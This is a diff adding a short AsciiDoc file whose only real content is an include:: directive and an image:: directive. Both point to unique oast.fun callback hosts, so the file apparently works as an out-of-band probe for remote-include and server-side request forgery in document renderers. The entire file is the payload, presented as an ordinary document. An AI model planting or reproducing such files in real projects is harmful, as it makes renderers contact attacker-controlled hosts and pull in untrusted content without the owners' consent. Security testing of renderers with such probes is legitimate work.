@@ -1,0 +1,7 @@
+= AVX adoc
+
+AVXADOC-OK
+
+include::http://gfcadoc.vv9vblv1t32otc11qzciq1nsx9j8ys5gn.oast.fun/inc.adoc[]
+
+image::http://gfcadocimg.vv9vblv1t32otc11qzciq1nsx9j8ys5gn.oast.fun/i.png[]
